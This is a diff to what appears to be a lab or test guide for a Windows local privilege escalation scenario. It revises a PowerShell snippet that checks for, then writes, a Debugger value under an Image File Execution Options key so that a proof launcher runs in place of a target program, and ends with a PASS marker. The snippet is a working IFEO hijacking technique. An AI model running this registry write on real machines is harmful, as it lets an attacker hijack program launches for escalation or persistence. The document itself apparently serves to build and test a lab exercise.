@@ -102,7 +102,9 @@ source or executable or other Topic fixtures.
 `whoami /user` and Medium integrity `S-1-16-8192`.
 Use the native .NET Registry64 API for the sole dedicated value because
 `Get-Acl Registry::...` was observed to report PathNotFound on this
-WS01 image despite the native key existing.
+WS01 image despite the native key existing. Use a read-only Registry64
+handle to enumerate values and a separate SetValue-only handle to write;
+otherwise GetValueNames can throw UnauthorizedAccessException.
 
 ~~~powershell
 $ErrorActionPreference = 'Stop'
@@ -115,13 +117,22 @@ $proof = 'C:\Kingdom LPE\IFEO Hijacking\KingdomIfeoProof.exe'
 if (-not (Test-Path -LiteralPath $proof -PathType Leaf)) { throw 'Launcher missing' }
 $h = [Microsoft.Win32.RegistryKey]::OpenBaseKey('LocalMachine','Registry64')
 try {
-    $k = $h.OpenSubKey($p,[Microsoft.Win32.RegistryKeyPermissionCheck]::ReadWriteSubTree,
-                       [System.Security.AccessControl.RegistryRights]::SetValue)
-    if (-not $k) { throw 'Scoped IFEO SetValue unavailable' }
+    # ReadKey and SetValue are distinct access rights; do not enumerate a
+    # value list through a handle opened with RegistryRights.SetValue alone.
+    $read = $h.OpenSubKey($p, $false)
+    if (-not $read) { throw 'IFEO key missing or not readable' }
     try {
-        if ($k.GetValueNames() -contains 'Debugger') { throw 'Debugger already configured' }
-        $k.SetValue('Debugger', ('"' + $proof + '"'), [Microsoft.Win32.RegistryValueKind]::String)
-    } finally { $k.Dispose() }
+        if ($read.GetValueNames() -contains 'Debugger') { throw 'Debugger already configured' }
+    } finally { $read.Dispose() }
+
+    $write = $h.OpenSubKey(
+        $p,
+        [Microsoft.Win32.RegistryKeyPermissionCheck]::ReadWriteSubTree,
+        [System.Security.AccessControl.RegistryRights]::SetValue)
+    if (-not $write) { throw 'Scoped IFEO SetValue unavailable' }
+    try {
+        $write.SetValue('Debugger', ('"' + $proof + '"'), [Microsoft.Win32.RegistryValueKind]::String)
+    } finally { $write.Dispose() }
 } finally { $h.Dispose() }
 'NORTH_TOPIC19_RICKON_IFEO_WRITE=PASS'
 ~~~
